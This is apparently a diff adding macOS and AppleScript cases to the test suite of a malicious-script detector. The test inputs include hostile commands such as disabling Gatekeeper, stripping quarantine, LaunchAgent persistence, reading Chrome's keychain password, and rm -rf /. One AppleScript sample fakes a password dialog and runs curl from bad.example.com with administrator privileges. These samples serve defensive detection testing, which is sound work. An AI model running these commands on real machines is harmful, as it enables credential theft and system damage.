@@ -11,6 +11,7 @@ from tests.bench import Bench
 from tests.findings import same
 
 SH, PY, PYC = "script/shell", "script/python", "script/python-bytecode"
+AS = "script/applescript"
 
 
 @pytest.fixture
@@ -61,6 +62,12 @@ def test_tricks_are_undone(kind: str, script: str, expected: str) -> None:
         ("./a -o stratum+tcp://pool.example:3333", {"cryptocurrency": "high"}),
         ("rm -rf /tmp/build", {}),
         ("rm -rf / --no-preserve-root", {"Deletes everything": "high"}),
+        ("xattr -d com.apple.quarantine a.app", {"check a downloaded file": "medium"}),
+        ("xattr -l a.app", {}),
+        ("sudo spctl --master-disable", {"protection of macOS": "high"}),
+        ("cp a.plist ~/Library/LaunchAgents/a.plist", {"run again by itself": "low"}),
+        ("security find-generic-password -wa Chrome", {"keychain": "medium"}),
+        ("dscl . -authonly ann $password", {"password is right": "high"}),
     ],
 )
 def test_shell(bench: Bench, script: str, expected: dict[str, str]) -> None:
@@ -89,6 +96,35 @@ def test_shell(bench: Bench, script: str, expected: dict[str, str]) -> None:
 )
 def test_python(bench: Bench, script: str, expected: dict[str, str]) -> None:
     same(bench.run(script.encode(), PY).findings, expected)
+
+
+ASKS = """display dialog "Enter your password to go on" default answer "" with hidden answer
+do shell script "curl http://bad.example.com/a -o a" with administrator privileges"""
+
+
+def test_applescript(bench: Bench) -> None:
+    expected = {
+        "asks for the user's password": "high",
+        "Runs commands in a shell": "low",
+        "as administrator": "low",
+        "Downloads something": "low",
+    }
+    report = bench.run(ASKS.encode(), AS)
+    same(report.findings, expected)
+    assert report.missed == ""
+    harmless = b'tell application "Finder"\n  display dialog "Done"\nend tell'
+    assert bench.run(harmless, AS).findings == {}
+
+
+def test_compiled_applescript(bench: Bench) -> None:
+    """Texts are kept in two forms, and the commands only as numbers."""
+    texts = "dscl . authonly ann secret".encode("utf-16-be") + b"\xff\x01do shell script\x00"
+    data = b"FasdUAS 1.101.10\x0e\x00\xff" + texts
+    report = bench.run(data, AS)
+    same(report.findings, {"password is right": "high", "Runs commands in a shell": "low"})
+    assert "only the texts" in report.missed
+    assert b"dscl . authonly ann secret\ndo shell script" in report.files["texts.txt"]
+    bench.damage([(data, AS)], times=30)
 
 
 def test_many_layers_come_off_at_once(bench: Bench) -> None:
